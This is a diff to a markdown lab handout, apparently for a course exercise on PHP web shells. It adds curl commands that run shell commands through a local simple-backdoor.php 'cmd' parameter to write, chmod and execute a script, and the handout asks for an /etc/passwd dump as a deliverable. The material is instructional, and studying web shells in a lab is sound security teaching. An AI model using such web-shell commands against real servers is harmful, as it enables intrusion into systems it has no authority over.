@@ -41,6 +41,21 @@ Note that the Get Request Parameter 'cmd' contains the string to be executed. To
 
 <img width="720" height="664" alt="image" src="https://github.com/user-attachments/assets/24e0fa5f-476a-4882-b96e-89af9cea436a" />
 
+
+***
+
+### Script 
+
+1. 
+```sh
+curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=echo+echo+roxi+rules+the+world+>+script.sh"
+curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=echo+echo+roxi+rules+the+world+>+script.sh"
+```
+
+2. Make it executable 'curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=chmod+755+script.sh"`
+
+3. Run the script `curl "http://127.0.0.1:8090/simple-backdoor.php?cmd=bash+script.sh"`
+
 ### Deliverable 1: Provide a screenshot of your own /etc/passwd dump similar to the one below
 
 <img width="720" height="664" alt="image" src="https://github.com/user-attachments/assets/24e0fa5f-476a-4882-b96e-89af9cea436a" />
@@ -55,8 +70,6 @@ Note that the Get Request Parameter 'cmd' contains the string to be executed. To
 
 <img width="517" height="94" alt="image" src="https://github.com/user-attachments/assets/d9fff95f-3ff4-4325-a92f-500657993811" />
 
-●   Try using your webshell and echo to create a script.sh file that has an arbitrary command in it.
+●   Try using your webshell and echo to create a script.sh file that has an arbitrary command in it. Change script.sh to executable, Run your script.sh file…here's an example:
 
-●   Change script.sh to executable
-
-●   Run your script.sh file…here's an example:
+<img width="588" height="97" alt="image" src="https://github.com/user-attachments/assets/44e31957-b296-49d1-8666-445c769c737c" />
